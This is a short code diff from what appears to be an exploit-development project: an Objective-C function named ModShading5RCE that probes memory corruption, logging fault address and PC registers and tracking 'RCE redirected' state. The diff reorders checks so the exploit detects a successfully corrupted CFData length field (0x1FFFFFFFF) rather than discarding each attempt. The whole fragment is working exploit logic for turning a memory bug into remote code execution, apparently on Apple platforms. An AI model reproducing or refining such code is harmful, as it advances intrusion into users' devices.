@@ -573,16 +573,20 @@ NSString *ModShading5RCE(void) {
                       (unsigned long long)g_far, (unsigned long long)g_pc,
                       (unsigned long long)g_esr]);
             if (!g_rce_redirected) continue;
-            if (CFDataGetBytePtr(d0) != (const uint8_t *)d0_bytes) {
-                AvePost([NSString stringWithFormat:@"112611 RCE: +%#llx moved _bytes, not "
-                          "_length - next offset", (unsigned long long)len_offs[li]]);
-                continue;
-            }
+            // LENGTH FIRST.  The handler's own measurement already showed
+            // CFDataGetLength(d0) == 8589934591 (== our 0x00000001FFFFFFFF) after
+            // the store, but this _bytes check ran first and sent every attempt
+            // to "next offset", so the verdict was always FAILED.
             if (CFDataGetLength(d0) > 0x1000) {
                 corrupted = 1; good_len_off = len_offs[li];
                 AvePost([NSString stringWithFormat:@"112611 RCE: LENGTH CORRUPTED via "
-                          "d0+%#llx -> CFDataGetLength=%ld",
-                          (unsigned long long)good_len_off, (long)CFDataGetLength(d0)]);
+                          "d0+%#llx -> CFDataGetLength=%ld (_bytes %s)",
+                          (unsigned long long)good_len_off, (long)CFDataGetLength(d0),
+                          CFDataGetBytePtr(d0) == (const uint8_t *)d0_bytes ? "intact" : "moved"]);
+            } else if (CFDataGetBytePtr(d0) != (const uint8_t *)d0_bytes) {
+                AvePost([NSString stringWithFormat:@"112611 RCE: +%#llx moved _bytes only "
+                          "(length still %ld) - next offset",
+                          (unsigned long long)len_offs[li], (long)CFDataGetLength(d0)]);
             }
         }
     }
